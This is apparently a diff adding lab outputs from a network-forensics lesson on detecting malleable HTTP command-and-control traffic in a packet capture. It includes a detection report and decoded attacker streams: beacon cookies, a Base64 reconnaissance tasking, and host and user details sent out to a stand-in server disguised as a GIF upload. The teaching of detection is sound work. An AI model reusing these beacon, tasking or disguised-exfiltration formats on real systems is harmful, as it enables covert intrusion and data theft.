@@ -1,0 +1,122 @@
+=== LAB 1 CMD 1: capinfos ===
+File name:           lesson24_http_c2_malleable.pcapng
+Number of packets:   170
+File size:           24 kB
+Capture duration:    219.104356 seconds
+
+=== LAB 1 CMD 2: HTTP requests overview (ip.dst, method, host, uri) ===
+tcp.stream	ip.dst	http.request.method	http.host	http.request.uri
+0	192.0.2.50	GET	intranet.ecacademy-lab.test	/dashboard
+1	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+2	192.0.2.50	GET	intranet.ecacademy-lab.test	/static/app.js
+3	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+4	192.0.2.50	GET	intranet.ecacademy-lab.test	/api/v1/notices
+5	198.51.100.91	POST	cdn-assets.analytics-sync.test	/submit.php?id=849201
+6	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+7	192.0.2.50	GET	intranet.ecacademy-lab.test	/static/styles.css
+8	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+9	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+10	192.0.2.50	GET	intranet.ecacademy-lab.test	/portal/profile
+11	198.51.100.91	POST	cdn-assets.analytics-sync.test	/submit.php?id=849201
+12	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+13	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+14	192.0.2.50	GET	intranet.ecacademy-lab.test	/api/v1/status
+15	198.51.100.91	POST	cdn-assets.analytics-sync.test	/submit.php?id=849201
+16	198.51.100.91	GET	cdn-assets.analytics-sync.test	/jquery-3.7.1.min.js
+
+=== LAB 1 CMD 3: User-Agent, Accept-Language & Referer audit ===
+     11 198.51.100.91	Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Trident/5.0)		
+      4 192.0.2.50	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	en-US,en;q=0.9	http://intranet.ecacademy-lab.test/dashboard
+      1 192.0.2.50	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	en-US,en;q=0.9	http://intranet.ecacademy-lab.test/portal/profile
+      1 192.0.2.50	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	en-US,en;q=0.9	http://intranet.ecacademy-lab.test/
+
+=== LAB 2 CMD 1: Cookie length and prefix inspection ===
+stream=0  dst=192.0.2.50     len=24  cookie=sid=a1b2c3d4; theme=dark...
+stream=1  dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDF8a...
+stream=2  dst=192.0.2.50     len=24  cookie=sid=a1b2c3d4; theme=dark...
+stream=3  dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDJ8a...
+stream=4  dst=192.0.2.50     len=24  cookie=sid=a1b2c3d4; theme=dark...
+stream=6  dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDN8a...
+stream=7  dst=192.0.2.50     len=24  cookie=sid=a1b2c3d4; theme=dark...
+stream=8  dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDR8a...
+stream=9  dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDV8a...
+stream=10 dst=192.0.2.50     len=24  cookie=sid=a1b2c3d4; theme=dark...
+stream=12 dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDZ8a...
+stream=13 dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDd8a...
+stream=14 dst=192.0.2.50     len=24  cookie=sid=a1b2c3d4; theme=dark...
+stream=16 dst=198.51.100.91  len=161 cookie=__cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDh8a...
+
+=== LAB 2 CMD 2: http_c2_hunter.py SOC scoring ===
+====================================================================================================
+HTTP MALLEABLE C2 HUNT REPORT :: lesson24_http_c2_malleable.pcapng
+====================================================================================================
+DST_IP          HOST                            REQS NO_LANG MAX_CK MAX_ENT MIME_BAD  VERDICT
+----------------------------------------------------------------------------------------------------
+192.0.2.50      intranet.ecacademy-lab.test        6       0     20    4.02        0  BENIGN (NORMAL BROWSING)
+198.51.100.91   cdn-assets.analytics-sync.test    11      11    152    5.41       11  CRITICAL (MALLEABLE HTTP C2)
+====================================================================================================
+
+=== LAB 3 CMD 1: Follow HTTP stream 3 (disguised jQuery GET with tasking) ===
+
+===================================================================
+Follow: http,ascii
+Filter: tcp.stream eq 3
+Node 0: 10.10.20.45:51207
+Node 1: 198.51.100.91:80
+355
+GET /jquery-3.7.1.min.js HTTP/1.1
+Host: cdn-assets.analytics-sync.test
+User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Trident/5.0)
+Accept: */*
+Cookie: __cfduid=QkVBQ09OfGlkPUNTLTg0OTIwMXxzZXE9MDJ8aG9zdD1XS1NUTi1GSU4tMDQ1fHVzZXI9Q09SUFxqLm1pbGxlcnxvcz1XaW4xMXxwaWQ9NDgxMnxub25jZT00NTEzYmQ5MDIyZTFmY2RiOWMxM2QwMmU=
+Connection: close
+
+
+	112
+HTTP/1.1 200 OK
+Server: Apache
+Content-Type: application/javascript
+Content-Length: 68
+Connection: close
+
+
+	68
+VEFTS3xpZD00MDJ8Y21kPXdob2FtaSAmJiBob3N0bmFtZSAmJiBpcGNvbmZpZyAvYWxs
+===================================================================
+
+=== LAB 3 CMD 2: Decode Cookie metadata & Base64 tasking from stream 3 ===
+BEACON|id=CS-849201|seq=02|host=WKSTN-FIN-045|user=CORP\j.miller|os=Win11|pid=4812|nonce=4513bd9022e1fcdb9c13d02e
+TASK|id=402|cmd=whoami && hostname && ipconfig /all
+
+=== LAB 3 CMD 3: Follow HTTP stream 5 (POST /submit.php fake GIF89a exfil) ===
+
+===================================================================
+Follow: http,ascii
+Filter: tcp.stream eq 5
+Node 0: 10.10.20.45:51214
+Node 1: 198.51.100.91:80
+219
+POST /submit.php?id=849201 HTTP/1.1
+Host: cdn-assets.analytics-sync.test
+User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Trident/5.0)
+Content-Type: image/gif
+Content-Length: 134
+Connection: close
+
+
+134
+GIF89aRVhGSUx8dGFzaz00MDJ8aG9zdD1XS1NUTi1GSU4tMDQ1fHVzZXI9Q09SUFxqLm1pbGxlcnxpcD0xMC4xMC4yMC40NXxndz0xMC4xMC4yMC4xfGRucz0xMC4xMC4xLjEw
+	100
+HTTP/1.1 200 OK
+Server: Apache
+Content-Type: text/plain
+Content-Length: 16
+Connection: close
+
+
+	16
+ACK|849201|OK|00
+===================================================================
+
+=== LAB 3 CMD 4: Strip GIF89a magic bytes & decode POST exfil from stream 5 ===
+EXFIL|task=402|host=WKSTN-FIN-045|user=CORP\j.miller|ip=10.10.20.45|gw=10.10.20.1|dns=10.10.1.10
